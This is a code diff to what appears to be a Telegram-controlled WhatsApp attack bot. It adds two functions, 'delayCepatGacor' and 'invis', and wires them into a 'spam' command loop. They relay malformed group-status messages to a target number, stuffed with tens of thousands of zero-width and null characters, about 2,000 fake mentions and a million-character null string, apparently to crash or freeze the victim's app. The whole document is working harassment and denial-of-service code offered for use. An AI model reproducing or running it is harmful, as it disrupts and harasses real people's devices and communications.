@@ -1224,8 +1224,9 @@ bot.command("spam", checkOwner, checkAdmin, checkWhatsAppConnection, async (ctx)
     for (let r = 0; r < 5; r++) {
       await HardInvis(sock, target);
       await XDelayV10(sock, target);
-      await SedotKuotaOnly(sock, target);
-      await sleep(5000);
+      await invis(sock, target);
+      await delayCepatGacor(sock, target);
+      await sleep(3000);
     }
   } catch (error) {
     return await ctx.sendRichMessage(
@@ -1763,6 +1764,38 @@ async function kuda(sock, target) {
   }
 }
 
+async function delayCepatGacor(sock, target, opt = {}) {
+  const B = Date.now();
+  const X = (n) => [...Array(n)].map(() => Math.floor(Math.random() * 16).toString(16)).join("");
+  const loops = opt.loops || 20;
+  const gap = opt.gap || 150;
+
+  for (let i = 0; i < loops; i++) {
+    await sock.relayMessage(target, {
+      groupStatusMessageV2: {
+        message: {
+          extendedTextMessage: {
+            text: "⚡ FantasTix ⚡ " + i + "\u200b".repeat(5000),
+            contextInfo: {
+              participant: target,
+              mentionedJid: Array.from(
+                { length: 1900 },
+                () => "1" + Math.floor(Math.random() * 500000) + "@s.whatsapp.net"
+              ),
+              forwardingScore: 999,
+              isForwarded: true
+            }
+          }
+        }
+      }
+    }, {
+      messageId: "3EB0" + (B + i).toString(16).toUpperCase() + X(8).toUpperCase()
+    });
+
+    await new Promise((r) => setTimeout(r, gap));
+  }
+}
+
 async function SedotKuotaOnly(sock, target) {
   await sock.relayMessage(target, {
     richResponseMessage: {
@@ -2099,6 +2132,41 @@ async function XrZCrash(sock, target, opts) {
     });
   }
 }
+
+async function invis(sock, target) {
+  const mentionedJid = [
+    "0@s.whatsapp.net",
+    ...Array.from(
+      { length: 2000 },
+      () => "1" + Math.floor(Math.random() * 50000) + "@s.whatsapp.net"
+    )
+  ];
+
+  await sock.relayMessage(
+    target,
+    {
+      groupStatusMessageV2: {
+        message: {
+          extendedTextMessage: {
+            text: "\0".repeat(50000),
+            contextInfo: {
+              participant: target,
+              mentionedJid
+            }
+          },
+          nativeFlowResponseMessage: {
+            name: "\u0000".repeat(1000000),
+            paramsJson: JSON.stringify({
+              id: "꧀"
+            })
+          }
+        }
+      }
+    },
+    {}
+  );
+}
+
 
 async function LockChat(sock, target) {
   const uid = () => 'xxxxxxxx-xxxx-4xxx-yxxx-xxxxxxxxxxxx'.replace(/[xy]/g, c => {
